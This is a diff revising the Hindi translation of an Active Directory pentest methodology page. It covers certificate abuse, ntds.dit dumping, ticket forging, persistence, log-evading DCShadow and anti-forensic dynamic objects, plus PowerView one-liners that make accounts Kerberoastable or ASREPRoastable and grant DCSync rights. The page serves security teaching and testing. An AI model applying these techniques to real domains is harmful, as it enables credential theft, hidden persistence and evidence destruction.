+### <span class="translation-source-anchor" id="certificate-theft"></span>प्रमाणपत्र चोरी
 
-Certificate theft या template abuse की कोशिश से पहले AD CS enrollment, certificate mapping और enumeration के लिए [AD Certificates overview](ad-certificates.md) देखें।
+प्रमाणपत्र चोरी या टेम्पलेट के दुरुपयोग से पहले AD CS नामांकन, प्रमाणपत्र मैपिंग और गणना के लिए [AD प्रमाणपत्रों का परिचय](ad-certificates.md) देखें।
 
-Compromised machine से **certificates gather** करना environment के अंदर privileges escalate करने का एक तरीका हो सकता है:
+समझौता की गई मशीन से **प्रमाणपत्र एकत्र करना** परिवेश के भीतर विशेषाधिकार बढ़ाने का एक तरीका हो सकता है:
 
 
 {{#ref}}
 ad-certificates/certificate-theft.md
 {{#endref}}
 
-### Certificate Templates Abuse
+### <span class="translation-source-anchor" id="certificate-templates-abuse"></span>प्रमाणपत्र टेम्पलेट का दुरुपयोग
 
-यदि **vulnerable templates** configured हैं, तो privileges escalate करने के लिए उनका abuse करना संभव है:
+यदि **असुरक्षित टेम्पलेट** कॉन्फ़िगर किए गए हैं, तो विशेषाधिकार बढ़ाने के लिए उनका दुरुपयोग किया जा सकता है:
 
 
 {{#ref}}
 ad-certificates/domain-escalation.md
 {{#endref}}
 
-## High-privilege account के साथ post-exploitation
+## <span class="translation-source-anchor" id="post-exploitation-with-high-privilege-account"></span>उच्च विशेषाधिकार वाले खाते के साथ पोस्ट-एक्सप्लॉइटेशन
 
-### Domain Credentials dump करना
+### <span class="translation-source-anchor" id="dumping-domain-credentials"></span>डोमेन क्रेडेंशियल डंप करना
 
-**Domain Admin** या इससे भी बेहतर **Enterprise Admin** privileges मिलने के बाद, आप **domain database**: _ntds.dit_ को **dump** कर सकते हैं।
+**डोमेन एडमिन** या इससे भी बेहतर **एंटरप्राइज़ एडमिन** विशेषाधिकार मिलने पर, आप **डंप** कर सकते हैं **डोमेन डेटाबेस**: _ntds.dit_।
 
-[**DCSync attack के बारे में अधिक जानकारी यहाँ है**](dcsync.md)।
+[**DCSync हमले के बारे में अधिक जानकारी यहाँ मिल सकती है**](dcsync.md)।
 
-[**NTDS.dit को steal करने के तरीके के बारे में अधिक जानकारी यहाँ है**](https://github.com/carlospolop/hacktricks/blob/master/windows-hardening/active-directory-methodology/broken-reference/README.md)
+[**NTDS.dit चुराने के तरीके के बारे में अधिक जानकारी यहाँ मिल सकती है**](https://github.com/carlospolop/hacktricks/blob/master/windows-hardening/active-directory-methodology/broken-reference/README.md)
 
-`ntds.dit` और `SYSTEM` hive वाली readable backup archive को extraction से पहले ही exposed directory material माना जाना चाहिए। पुराना password hash होने से अन्य object attributes सुरक्षित नहीं हो जाते: `description` जैसे fields में credentials या operational notes हो सकते हैं। पहले archive member names देखें और extracted database contents को routine enumeration output से बाहर रखें।
+`ntds.dit` और `SYSTEM` हाइव वाला ऐसा पठनीय बैकअप संग्रह, जिससे अभी सामग्री निकाली भी न गई हो, उजागर डायरेक्टरी सामग्री माना जाना चाहिए। पुराना पासवर्ड हैश होने से ऑब्जेक्ट के अन्य एट्रिब्यूट सुरक्षित नहीं हो जाते: `description` जैसे फ़ील्ड में क्रेडेंशियल या परिचालन संबंधी नोट हो सकते हैं। पहले संग्रह के सदस्यों के नामों की जाँच करें और निकाले गए डेटाबेस की सामग्री को सामान्य गणना आउटपुट से बाहर रखें।
 
-### Persistence के रूप में Privesc
+### <span class="translation-source-anchor" id="privesc-as-persistence"></span>स्थायित्व के लिए विशेषाधिकार वृद्धि
 
-पहले चर्चा की गई कुछ techniques का use persistence के लिए किया जा सकता है।\
+पहले चर्चा की गई कुछ तकनीकों का उपयोग स्थायित्व के लिए किया जा सकता है।\
 उदाहरण के लिए, आप यह कर सकते हैं:
 
-- Users को [**Kerberoast**](kerberoast.md) के लिए vulnerable बनाना
+- उपयोगकर्ताओं को [**Kerberoast**](kerberoast.md) के प्रति असुरक्षित बनाएँ
 
   ```bash
   Set-DomainObject -Identity <username> -Set @{serviceprincipalname="fake/NOTHING"}r
   ```
 
-- उपयोगकर्ताओं को [**ASREPRoast**](asreproast.md) के प्रति असुरक्षित बनाएं
+- उपयोगकर्ताओं को [**ASREPRoast**](asreproast.md) के प्रति असुरक्षित बनाएँ
 
   ```bash
   Set-DomainObject -Identity <username> -XOR @{UserAccountControl=4194304}
@@ -636,107 +636,107 @@ ad-certificates/domain-escalation.md
   Add-DomainObjectAcl -TargetIdentity "DC=SUB,DC=DOMAIN,DC=LOCAL" -PrincipalIdentity bfarmer -Rights DCSync
   ```
 
-### Silver Ticket
+### <span class="translation-source-anchor" id="silver-ticket"></span>सिल्वर टिकट
 
-**Silver Ticket attack** में किसी विशिष्ट service के लिए **NTLM hash** (उदाहरण के लिए, **PC account का hash**) का उपयोग करके एक **वैध Ticket Granting Service (TGS) ticket** बनाया जाता है। इस तरीके का उपयोग **service privileges तक पहुँचने** के लिए किया जाता है।
+**सिल्वर टिकट हमला** किसी विशिष्ट सेवा के लिए **वैध टिकट ग्रांटिंग सर्विस (TGS) टिकट** बनाने हेतु **NTLM हैश** (उदाहरण के लिए, **PC खाते का हैश**) का उपयोग करता है। इस विधि का उपयोग **सेवा के विशेषाधिकारों तक पहुँचने** के लिए किया जाता है।
 
 
 {{#ref}}
 silver-ticket.md
 {{#endref}}
 
-### Golden Ticket
+### <span class="translation-source-anchor" id="golden-ticket"></span>गोल्डन टिकट
 
-**Golden Ticket attack** में attacker को Active Directory (AD) environment में **krbtgt account का NTLM hash** प्राप्त होता है। यह account विशेष है, क्योंकि इसका उपयोग सभी **Ticket Granting Tickets (TGTs)** पर हस्ताक्षर करने के लिए किया जाता है। AD network में authentication के लिए ये tickets आवश्यक हैं।
+**गोल्डन टिकट हमले** में हमलावर किसी Active Directory (AD) परिवेश में **krbtgt खाते के NTLM हैश** तक पहुँच प्राप्त करता है। यह खाता विशेष है, क्योंकि इसका उपयोग सभी **टिकट ग्रांटिंग टिकट (TGT)** पर हस्ताक्षर करने के लिए किया जाता है, जो AD नेटवर्क के भीतर प्रमाणीकरण के लिए आवश्यक हैं।
 
-यह hash मिलने के बाद, attacker अपनी पसंद के किसी भी account के लिए **TGTs** बना सकता है (Silver ticket attack).
+एक बार हमलावर को यह हैश मिल जाए, तो वह अपनी पसंद के किसी भी खाते के लिए **TGTs** बना सकता है (सिल्वर टिकट हमला)।
 
 
 {{#ref}}
 golden-ticket.md
 {{#endref}}
 
-### Diamond Ticket
+### <span class="translation-source-anchor" id="diamond-ticket"></span>डायमंड टिकट
 
-ये golden tickets जैसे होते हैं, लेकिन इन्हें इस तरह forge किया जाता है कि **आम golden ticket detection mechanisms को bypass किया जा सके।**
+ये गोल्डन टिकट जैसे होते हैं, जिन्हें इस तरह जाली बनाया जाता है कि वे **गोल्डन टिकट का पता लगाने वाले आम तंत्रों को चकमा दे सकें।**
 
 
 {{#ref}}
 diamond-ticket.md
 {{#endref}}
 
-### **Certificates Account Persistence**
+### <span class="translation-source-anchor" id="certificates-account-persistence"></span>**प्रमाणपत्रों के माध्यम से खाते में बने रहना**
 
-**किसी account के certificates होना या उन्हें request कर पाना**, उस user के account में persistence बनाए रखने का बहुत अच्छा तरीका है (भले ही वह password बदल दे):
+**किसी खाते के प्रमाणपत्र रखना या उनका अनुरोध कर पाना** उपयोगकर्ता के खाते में बने रहने का एक बहुत अच्छा तरीका है (भले ही वह पासवर्ड बदल दे):
 
 
 {{#ref}}
 ad-certificates/account-persistence.md
 {{#endref}}
 
-### **Certificates Domain Persistence**
+### <span class="translation-source-anchor" id="certificates-domain-persistence"></span>**प्रमाणपत्रों के माध्यम से डोमेन में बने रहना**
 
-**Certificates का उपयोग करके domain में उच्च privileges के साथ persistence बनाए रखना भी संभव है:**
+**डोमेन के भीतर उच्च विशेषाधिकारों के साथ बने रहने के लिए प्रमाणपत्रों का उपयोग भी किया जा सकता है:**
 
 
 {{#ref}}
 ad-certificates/domain-persistence.md
 {{#endref}}
 
-### AdminSDHolder Group
+### <span class="translation-source-anchor" id="adminsdholder-group"></span>AdminSDHolder समूह
 
-Active Directory में **AdminSDHolder** object, **privileged groups** (जैसे Domain Admins और Enterprise Admins) पर एक मानक **Access Control List (ACL)** लागू करके उनकी सुरक्षा सुनिश्चित करता है, ताकि अनधिकृत बदलावों को रोका जा सके। हालांकि, इस feature का दुरुपयोग किया जा सकता है: यदि attacker AdminSDHolder की ACL में बदलाव करके किसी सामान्य user को पूरा access दे दे, तो उस user को सभी privileged groups पर व्यापक नियंत्रण मिल जाता है। इस तरह सुरक्षा के लिए बनाया गया यह उपाय उल्टा असर डाल सकता है और अनधिकृत access दे सकता है, जब तक कि इसकी बारीकी से निगरानी न की जाए।
+Active Directory में **AdminSDHolder** ऑब्जेक्ट **विशेषाधिकार प्राप्त समूहों** (जैसे Domain Admins और Enterprise Admins) की सुरक्षा सुनिश्चित करता है। यह अनधिकृत बदलावों को रोकने के लिए इन समूहों पर एक मानक **एक्सेस कंट्रोल लिस्ट (ACL)** लागू करता है। हालाँकि, इस सुविधा का दुरुपयोग किया जा सकता है; यदि कोई हमलावर AdminSDHolder की ACL में बदलाव करके किसी सामान्य उपयोगकर्ता को पूर्ण पहुँच दे दे, तो उस उपयोगकर्ता को सभी विशेषाधिकार प्राप्त समूहों पर व्यापक नियंत्रण मिल जाता है। इस प्रकार, सुरक्षा के लिए बनाया गया यह उपाय उल्टा असर डाल सकता है और बिना उचित निगरानी के अनुचित पहुँच की अनुमति दे सकता है।
 
-[**AdminDSHolder Group के बारे में अधिक जानकारी यहाँ।**](privileged-groups-and-token-privileges.md#adminsdholder-group)
+[**AdminDSHolder समूह के बारे में अधिक जानकारी यहाँ।**](privileged-groups-and-token-privileges.md#adminsdholder-group)
 
-### DSRM Credentials
+### <span class="translation-source-anchor" id="dsrm-credentials"></span>DSRM क्रेडेंशियल
 
-हर **Domain Controller (DC)** के अंदर एक **local administrator** account मौजूद होता है। ऐसी machine पर admin rights प्राप्त करने के बाद, **mimikatz** का उपयोग करके local Administrator hash निकाला जा सकता है। इसके बाद, **इस password का उपयोग सक्षम करने** के लिए registry में बदलाव करना ज़रूरी है, जिससे local Administrator account तक remote access मिल सके।
+हर **डोमेन कंट्रोलर (DC)** में एक **स्थानीय प्रशासक** खाता होता है। ऐसी मशीन पर एडमिन अधिकार प्राप्त करके, **mimikatz** का उपयोग करके स्थानीय Administrator हैश निकाला जा सकता है। इसके बाद, इस पासवर्ड का उपयोग **सक्षम करने** के लिए रजिस्ट्री में बदलाव करना आवश्यक है, जिससे स्थानीय Administrator खाते तक दूरस्थ पहुँच मिल सके।
 
 
 {{#ref}}
 dsrm-credentials.md
 {{#endref}}
 
-### ACL Persistence
+### <span class="translation-source-anchor" id="acl-persistence"></span>ACL के माध्यम से बने रहना
 
-आप किसी **user** को कुछ खास domain objects पर **विशेष permissions दे सकते हैं**, जिनकी मदद से वह user **भविष्य में privileges escalate** कर सकता है।
+आप किसी **उपयोगकर्ता** को कुछ विशिष्ट डोमेन ऑब्जेक्ट पर **विशेष अनुमतियाँ** **दे** सकते हैं, जिससे वह उपयोगकर्ता **भविष्य में विशेषाधिकार बढ़ा सके**।
 
 
 {{#ref}}
 acl-persistence-abuse/
 {{#endref}}
 
-### Security Descriptors
+### <span class="translation-source-anchor" id="security-descriptors"></span>सुरक्षा डिस्क्रिप्टर
 
-**Security descriptors** का उपयोग यह **store करने** के लिए किया जाता है कि किसी **object** के पास दूसरे **object** पर कौन-सी **permissions** हैं। किसी object के **security descriptor** में बस **थोड़ा-सा बदलाव** करके, privileged group का member बने बिना भी उस object पर बहुत उपयोगी privileges प्राप्त किए जा सकते हैं।
+**सुरक्षा डिस्क्रिप्टर** का उपयोग यह **संग्रहित** करने के लिए किया जाता है कि किसी **ऑब्जेक्ट** के पास किसी **ऑब्जेक्ट** **पर** कौन-सी **अनुमतियाँ** हैं। यदि आप किसी ऑब्जेक्ट के **सुरक्षा डिस्क्रिप्टर** में बस **थोड़ा-सा बदलाव** **कर** सकते हैं, तो किसी विशेषाधिकार प्राप्त समूह का सदस्य बने बिना उस ऑब्जेक्ट पर बहुत उपयोगी विशेषाधिकार प्राप्त कर सकते हैं।
 
 
 {{#ref}}
 security-descriptors.md
 {{#endref}}
 
-### Dynamic Objects Anti-Forensics / Evasion
+### <span class="translation-source-anchor" id="dynamic-objects-anti-forensics--evasion"></span>डायनेमिक ऑब्जेक्ट: फॉरेंसिक-विरोधी उपाय / बचाव
 
-`dynamicObject` auxiliary class का दुरुपयोग करके, `entryTTL`/`msDS-Entry-Time-To-Die` के साथ थोड़े समय के लिए मौजूद principals/GPOs/DNS records बनाएँ। ये tombstones छोड़े बिना खुद मिट जाते हैं और LDAP evidence मिटा देते हैं, जबकि orphan SIDs, टूटे हुए `gPLink` references या cached DNS responses बने रहते हैं (उदाहरण के लिए, AdminSDHolder ACE pollution या malicious `gPCFileSysPath`/AD-integrated DNS redirects)।
+अल्पकालिक प्रिंसिपल/GPO/DNS रिकॉर्ड बनाने के लिए `dynamicObject` सहायक क्लास का दुरुपयोग करें, जिनमें `entryTTL`/`msDS-Entry-Time-To-Die` का उपयोग हो; ये टॉम्बस्टोन बनाए बिना अपने-आप मिट जाते हैं, जिससे LDAP साक्ष्य मिट जाता है, जबकि अनाथ SID बने रहते हैं, टूटे हुए `gPLink` संदर्भ या कैश किए गए DNS प्रतिसाद (उदाहरण के लिए, AdminSDHolder ACE प्रदूषण या दुर्भावनापूर्ण `gPCFileSysPath`/AD-एकीकृत DNS रीडायरेक्ट)।
 
 {{#ref}}
 ad-dynamic-objects-anti-forensics.md
 {{#endref}}
 
-### Skeleton Key
+### <span class="translation-source-anchor" id="skeleton-key"></span>स्केलेटन की
 
-सभी domain accounts तक access पाने के लिए, memory में **LSASS** को बदलकर एक **universal password** बनाएँ।
+सभी डोमेन खातों तक पहुँच देने वाला **सार्वभौमिक पासवर्ड** बनाने के लिए, मेमोरी में **LSASS** को संशोधित करें।
 
 
 {{#ref}}
 skeleton-key.md
 {{#endref}}
 
-### Custom SSP
+### <span class="translation-source-anchor" id="custom-ssp"></span>कस्टम SSP
 
-[यहाँ जानें कि SSP (Security Support Provider) क्या है।](../authentication-credentials-uac-and-efs/index.html#security-support-provider-interface-sspi)\
-Machine तक access करने के लिए इस्तेमाल किए गए **credentials** को **clear text** में **capture** करने के लिए आप अपना **SSP** बना सकते हैं।
+[SSP (सिक्योरिटी सपोर्ट प्रोवाइडर) क्या है, यह यहाँ जानें।](../authentication-credentials-uac-and-efs/index.html#security-support-provider-interface-sspi)\
+मशीन तक पहुँचने के लिए इस्तेमाल किए गए **क्रेडेंशियल** को **सादे पाठ** में **कैप्चर** करने के लिए आप अपना **खुद का SSP** बना सकते हैं।
 
 
 {{#ref}}
@@ -745,17 +745,17 @@ custom-ssp.md
 
 ### DCShadow
 
-यह AD में एक **नया Domain Controller** register करता है और उसका उपयोग निर्दिष्ट objects पर attributes (SIDHistory, SPNs...) **push** करने के लिए करता है, बिना उन **modifications** के बारे में कोई **logs** छोड़े। आपके पास **DA** privileges होने चाहिए और आप **root domain** के अंदर होने चाहिए।\
-ध्यान दें कि गलत data इस्तेमाल करने पर बहुत भद्दे logs दिखाई देंगे।
+यह AD में एक **नया डोमेन कंट्रोलर** पंजीकृत करता है और निर्दिष्ट ऑब्जेक्ट पर **एट्रिब्यूट पुश** करने के लिए इसका उपयोग करता है (SIDHistory, SPNs...) **बिना** **संशोधनों** के बारे में कोई **लॉग** छोड़े। आपको **रूट डोमेन** के भीतर होना चाहिए और आपके पास **DA विशेषाधिकार** होने चाहिए।\
+ध्यान दें कि गलत डेटा इस्तेमाल करने पर काफी भद्दे लॉग दिखाई देंगे।
 
 
 {{#ref}}
 dcshadow.md
 {{#endref}}
 
-### LAPS Persistence
+### <span class="translation-source-anchor" id="laps-persistence"></span>LAPS दृढ़ता
 
-पहले हमने चर्चा की थी कि **LAPS passwords पढ़ने की पर्याप्त permission** होने पर privileges को कैसे escalate किया जा सकता है। हालांकि, इन passwords का उपयोग **persistence बनाए रखने** के लिए भी किया जा सकता है।\
+हमने पहले चर्चा की थी कि यदि आपके पास **LAPS पासवर्ड पढ़ने की पर्याप्त अनुमति** है, तो विशेषाधिकार कैसे बढ़ाए जाएँ। हालाँकि, इन पासवर्डों का उपयोग **पहुंच बनाए रखने** के लिए भी किया जा सकता है।\
 देखें:
 
 
@@ -763,62 +763,62 @@ dcshadow.md
 laps.md
 {{#endref}}
 
-## Forest Privilege Escalation - Domain Trusts
+## <span class="translation-source-anchor" id="forest-privilege-escalation---domain-trusts"></span>फ़ॉरेस्ट में विशेषाधिकार वृद्धि - डोमेन ट्रस्ट
 
-Microsoft **Forest** को security boundary मानता है। इसका अर्थ है कि **एक domain compromise होने से संभावित रूप से पूरा Forest compromise हो सकता है**।<sup>[[1]](#references)</sup>
+Microsoft **फ़ॉरेस्ट** को सुरक्षा सीमा मानता है। इसका अर्थ है कि **एक डोमेन से समझौता होने पर संभावित रूप से पूरा फ़ॉरेस्ट भी समझौता-ग्रस्त हो सकता है**।<sup>[[1]](#references)</sup>
 
-### <span class="translation-source-anchor" id="basic-information"></span>बुनियादी जानकारी
+### <span class="translation-source-anchor" id="basic-information"></span>मूल जानकारी
 
-[**Domain trust**](<http://technet.microsoft.com/en-us/library/cc759554(v=ws.10).aspx>) एक security mechanism है, जो एक **domain** के user को दूसरे **domain** के resources तक access करने देता है। यह मूलतः दोनों domains के authentication systems के बीच एक connection बनाता है, जिससे authentication verification आसानी से हो पाता है। जब domains के बीच trust स्थापित होता है, तो वे अपने **Domain Controllers (DCs)** में कुछ विशिष्ट **keys** का आदान-प्रदान करके उन्हें सुरक्षित रखते हैं। ये keys trust की अखंडता के लिए महत्वपूर्ण हैं।
+एक [**डोमेन ट्रस्ट**](<http://technet.microsoft.com/en-us/library/cc759554(v=ws.10).aspx>) एक सुरक्षा तंत्र है, जो एक **डोमेन** के उपयोगकर्ता को दूसरे **डोमेन** के संसाधनों तक पहुँचने की अनुमति देता है। यह मूलतः दोनों डोमेनों के प्रमाणीकरण प्रणालियों के बीच एक कड़ी बनाता है, जिससे प्रमाणीकरण सत्यापन निर्बाध रूप से हो पाते हैं। जब डोमेन ट्रस्ट स्थापित करते हैं, तो वे अपने **डोमेन कंट्रोलरों (DCs)** में विशिष्ट **कुंजियों** का आदान-प्रदान करते हैं और उन्हें बनाए रखते हैं, जो ट्रस्ट की अखंडता के लिए अत्यंत महत्वपूर्ण हैं।
 
-आम तौर पर, यदि कोई user किसी **trusted domain** में service तक access करना चाहता है, तो उसे पहले अपने domain के DC से एक विशेष ticket माँगना होता है, जिसे **inter-realm TGT** कहते हैं। यह TGT उस साझा **key** से encrypt किया जाता है, जिस पर दोनों domains सहमत होते हैं। फिर user service ticket (**TGS**) पाने के लिए यह TGT **trusted domain के DC** को देता है। Trusted domain का DC inter-realm TGT को सफलतापूर्वक validate करने पर TGS जारी करता है, जिससे user को service तक access मिलता है।
+सामान्य स्थिति में, यदि कोई उपयोगकर्ता किसी **विश्वसनीय डोमेन** में किसी सेवा तक पहुँचना चाहता है, तो उसे पहले अपने डोमेन के DC से **इंटर-रीयल्म TGT** नामक एक विशेष टिकट का अनुरोध करना होता है। यह TGT एक साझा **कुंजी** से एन्क्रिप्ट किया जाता है, जिस पर दोनों डोमेन सहमत हुए होते हैं। इसके बाद उपयोगकर्ता सेवा टिकट (**TGS**) प्राप्त करने के लिए यह TGT **विश्वसनीय डोमेन के DC** को प्रस्तुत करता है। विश्वसनीय डोमेन के DC द्वारा इंटर-रीयल्म TGT का सफलतापूर्वक सत्यापन करने पर, वह TGS जारी करता है, जिससे उपयोगकर्ता को सेवा तक पहुँच मिलती है।
 
 **चरण**:
 
-1. **Domain 1** का **client computer**, अपने **NTLM hash** का उपयोग करके अपने **Domain Controller (DC1)** से **Ticket Granting Ticket (TGT)** माँगकर प्रक्रिया शुरू करता है।
-2. Client का authentication सफल होने पर DC1 एक नया TGT जारी करता है।
-3. इसके बाद client, **Domain 2** के resources तक access करने के लिए आवश्यक **inter-realm TGT**, DC1 से माँगता है।
-4. Inter-realm TGT को DC1 और DC2 के बीच two-way domain trust के तहत साझा **trust key** से encrypt किया जाता है।
-5. Client inter-realm TGT को **Domain 2 के Domain Controller (DC2)** के पास ले जाता है।
-6. DC2 अपनी साझा trust key का उपयोग करके inter-realm TGT को verify करता है। TGT वैध होने पर, वह Domain 2 में उस server के लिए **Ticket Granting Service (TGS)** जारी करता है, जिस तक client access करना चाहता है।
-7. अंत में, client यह TGS server को देता है। यह server के account hash से encrypt किया गया होता है और इससे client को Domain 2 की service तक access मिलता है।
+1. **डोमेन 1** का एक **क्लाइंट कंप्यूटर** अपने **NTLM हैश** का उपयोग करके अपने **डोमेन कंट्रोलर (DC1)** से **टिकट ग्रांटिंग टिकट (TGT)** का अनुरोध करके प्रक्रिया शुरू करता है।
+2. यदि क्लाइंट का सफलतापूर्वक प्रमाणीकरण हो जाता है, तो DC1 एक नया TGT जारी करता है।
+3. इसके बाद क्लाइंट DC1 से **इंटर-रीयल्म TGT** का अनुरोध करता है, जिसकी **डोमेन 2** में संसाधनों तक पहुँचने के लिए आवश्यकता होती है।
+4. इंटर-रीयल्म TGT को **ट्रस्ट कुंजी** से एन्क्रिप्ट किया जाता है, जिसे दो-तरफ़ा डोमेन ट्रस्ट के हिस्से के रूप में DC1 और DC2 साझा करते हैं।
+5. क्लाइंट इंटर-रीयल्म TGT को **डोमेन 2 के डोमेन कंट्रोलर (DC2)** के पास ले जाता है।
+6. DC2 अपनी साझा ट्रस्ट कुंजी का उपयोग करके इंटर-रीयल्म TGT की पुष्टि करता है और, यदि यह मान्य हो, तो क्लाइंट जिस सर्वर तक पहुँचना चाहता है, उसके लिए डोमेन 2 में **टिकट ग्रांटिंग सर्विस (TGS)** जारी करता है।
+7. अंत में, क्लाइंट इस TGS को सर्वर के सामने प्रस्तुत करता है। सर्वर के खाते के हैश से एन्क्रिप्ट किया गया यह TGS, डोमेन 2 की सेवा तक पहुँच दिलाता है।
 
-### Different trusts
+### <span class="translation-source-anchor" id="different-trusts"></span>अलग-अलग ट्रस्ट
 
-यह ध्यान रखना ज़रूरी है कि **trust एकतरफ़ा या दोतरफ़ा हो सकता है**। दोतरफ़ा trust में दोनों domains एक-दूसरे पर trust करते हैं। **एकतरफ़ा** trust में एक domain **trusted** और दूसरा **trusting** domain होता है। इस स्थिति में, आप केवल trusted domain से trusting domain के resources तक access कर पाएँगे।
+यह ध्यान रखना महत्वपूर्ण है कि **ट्रस्ट एक-तरफ़ा या दो-तरफ़ा हो सकता है**। दो-तरफ़ा विकल्प में, दोनों डोमेन एक-दूसरे पर भरोसा करते हैं, लेकिन **एक-तरफ़ा** ट्रस्ट संबंध में एक डोमेन **विश्वसनीय** और दूसरा **भरोसा करने वाला** डोमेन होता है। आखिरी स्थिति में, **आप विश्वसनीय डोमेन से केवल भरोसा करने वाले डोमेन के संसाधनों तक पहुँच पाएँगे**।
 
-यदि Domain A, Domain B पर trust करता है, तो A, trusting domain है और B, trusted domain है। इसके अलावा, **Domain A** में यह **Outbound trust** होगा और **Domain B** में **Inbound trust** होगा।
+यदि डोमेन A, डोमेन B पर भरोसा करता है, तो A भरोसा करने वाला डोमेन है और B विश्वसनीय डोमेन है। इसके अलावा, **डोमेन A** में यह **आउटबाउंड ट्रस्ट** होगा, जबकि **डोमेन B** में यह **इनबाउंड ट्रस्ट** होगा।
 
-**अलग-अलग trusting relationships**
+**अलग-अलग ट्रस्ट संबंध**
 
-- **Parent-Child Trusts**: यह उसी forest में एक आम व्यवस्था है, जहाँ child domain अपने parent domain के साथ अपने-आप two-way transitive trust स्थापित करता है। इसका अर्थ है कि authentication requests parent और child के बीच आसानी से जा सकती हैं।
-- **Cross-link Trusts**: इन्हें "shortcut trusts" भी कहा जाता है। ये child domains के बीच referral प्रक्रिया तेज़ करने के लिए स्थापित किए जाते हैं। जटिल forests में, authentication referrals को आम तौर पर forest root तक ऊपर जाना पड़ता है और फिर target domain तक नीचे आना पड़ता है। Cross-links बनाने से यह रास्ता छोटा हो जाता है, जो भौगोलिक रूप से दूर-दूर स्थित environments में विशेष रूप से उपयोगी है।
-- **External Trusts**: ये अलग-अलग, असंबंधित domains के बीच स्थापित किए जाते हैं और स्वभाव से non-transitive होते हैं। [Microsoft के documentation](<https://technet.microsoft.com/en-us/library/cc773178(v=ws.10).aspx>) के अनुसार, external trusts उस domain के resources तक access के लिए उपयोगी हैं जो current forest के बाहर हो और forest trust से जुड़ा न हो। External trusts में SID filtering से सुरक्षा मज़बूत होती है।
-- **Tree-root Trusts**: ये forest root domain और नए जोड़े गए tree root के बीच अपने-आप स्थापित होते हैं। आम तौर पर कम दिखाई देने वाले tree-root trusts, forest में नए domain trees जोड़ने के लिए महत्वपूर्ण हैं। ये नए trees को एक विशिष्ट domain name बनाए रखने देते हैं और two-way transitivity सुनिश्चित करते हैं। अधिक जानकारी [Microsoft की guide](<https://technet.microsoft.com/en-us/library/cc773178(v=ws.10).aspx>) में मिल सकती है।
-- **Forest Trusts**: इस प्रकार का trust, दो forest root domains के बीच two-way transitive trust होता है। सुरक्षा बढ़ाने के लिए इसमें SID filtering भी लागू होती है।
-- **MIT Trusts**: ये non-Windows, [RFC4120-compliant](https://tools.ietf.org/html/rfc4120) Kerberos domains के साथ स्थापित किए जाते हैं। MIT trusts कुछ विशेष environments के लिए होते हैं, जिन्हें Windows ecosystem से बाहर के Kerberos-based systems के साथ integration की ज़रूरत होती है।
+- **पैरेंट-चाइल्ड ट्रस्ट**: एक ही फ़ॉरेस्ट में यह आम व्यवस्था है, जिसमें चाइल्ड डोमेन का अपने पैरेंट डोमेन के साथ अपने-आप दो-तरफ़ा ट्रांज़िटिव ट्रस्ट बन जाता है। मूलतः, इसका अर्थ है कि प्रमाणीकरण अनुरोध पैरेंट और चाइल्ड के बीच निर्बाध रूप से आ-जा सकते हैं।
+- **क्रॉस-लिंक ट्रस्ट**: इन्हें "शॉर्टकट ट्रस्ट" भी कहा जाता है। रेफ़रल प्रक्रिया तेज़ करने के लिए इन्हें चाइल्ड डोमेन के बीच स्थापित किया जाता है। जटिल फ़ॉरेस्ट में, प्रमाणीकरण रेफ़रल को आमतौर पर फ़ॉरेस्ट रूट तक ऊपर और फिर लक्ष्य डोमेन तक नीचे जाना पड़ता है। क्रॉस-लिंक बनाने से यह रास्ता छोटा हो जाता है, जो भौगोलिक रूप से दूर-दूर तक फैले परिवेशों में विशेष रूप से लाभदायक है।
+- **एक्सटर्नल ट्रस्ट**: ये अलग-अलग, असंबंधित डोमेन के बीच स्थापित किए जाते हैं और स्वभाव से नॉन-ट्रांज़िटिव होते हैं। [Microsoft के दस्तावेज़](<https://technet.microsoft.com/en-us/library/cc773178(v=ws.10).aspx>) के अनुसार, एक्सटर्नल ट्रस्ट उन डोमेन के संसाधनों तक पहुँचने के लिए उपयोगी हैं जो मौजूदा फ़ॉरेस्ट के बाहर हैं और फ़ॉरेस्ट ट्रस्ट से जुड़े नहीं हैं। एक्सटर्नल ट्रस्ट के साथ SID फ़िल्टरिंग से सुरक्षा मज़बूत होती है।
+- **ट्री-रूट ट्रस्ट**: ये फ़ॉरेस्ट रूट डोमेन और नए जोड़े गए ट्री रूट के बीच अपने-आप स्थापित हो जाते हैं। हालाँकि इनका सामना आम तौर पर नहीं होता, ट्री-रूट ट्रस्ट फ़ॉरेस्ट में नए डोमेन ट्री जोड़ने के लिए महत्वपूर्ण हैं। इनसे वे अपना अनूठा डोमेन नाम बनाए रख पाते हैं और दो-तरफ़ा ट्रांज़िटिविटी सुनिश्चित होती है। अधिक जानकारी [Microsoft की मार्गदर्शिका](<https://technet.microsoft.com/en-us/library/cc773178(v=ws.10).aspx>) में मिल सकती है।
+- **फ़ॉरेस्ट ट्रस्ट**: यह दो फ़ॉरेस्ट रूट डोमेन के बीच दो-तरफ़ा ट्रांज़िटिव ट्रस्ट होता है और सुरक्षा बढ़ाने के लिए SID फ़िल्टरिंग भी लागू करता है।
+- **MIT ट्रस्ट**: ये गैर-Windows, [RFC4120-अनुरूप](https://tools.ietf.org/html/rfc4120) Kerberos डोमेन के साथ स्थापित किए जाते हैं। MIT ट्रस्ट कुछ विशेष प्रकार के परिवेशों के लिए हैं, जहाँ Windows इकोसिस्टम के बाहर Kerberos-आधारित सिस्टम के साथ एकीकरण की आवश्यकता होती है।
 
-#### **Trusting relationships** में अन्य अंतर
+#### <span class="translation-source-anchor" id="other-differences-in-trusting-relationships"></span>**ट्रस्ट संबंधों** में अन्य अंतर
 
-- Trust relationship **transitive** भी हो सकता है (A, B पर trust करता है; B, C पर trust करता है; तो A, C पर trust करता है) या **non-transitive**।
-- Trust relationship को **bidirectional trust** (दोनों एक-दूसरे पर trust करते हैं) या **one-way trust** (उनमें से केवल एक दूसरे पर trust करता है) के रूप में स्थापित किया जा सकता है।
+- विश्वास संबंध **ट्रांज़िटिव** भी हो सकता है (A, B पर भरोसा करता है; B, C पर भरोसा करता है, तो A, C पर भरोसा करता है) या **नॉन-ट्रांज़िटिव**।
+- विश्वास संबंध को **द्विदिशीय विश्वास** (दोनों एक-दूसरे पर भरोसा करते हैं) या **एकतरफ़ा विश्वास** (उनमें से केवल एक दूसरे पर भरोसा करता है) के रूप में स्थापित किया जा सकता है।
 
-### Attack Path
+### <span class="translation-source-anchor" id="attack-path"></span>अटैक पाथ
 
-1. Trusting relationships की **enumeration** करें।
-2. जाँचें कि किसी **security principal** (user/group/computer) को **दूसरे domain** के resources तक **access** है या नहीं; शायद ACE entries के ज़रिए या दूसरे domain के groups का member होने के कारण। **Domains के बीच relationships** देखें (संभवतः trust इसी वजह से बनाया गया था)।
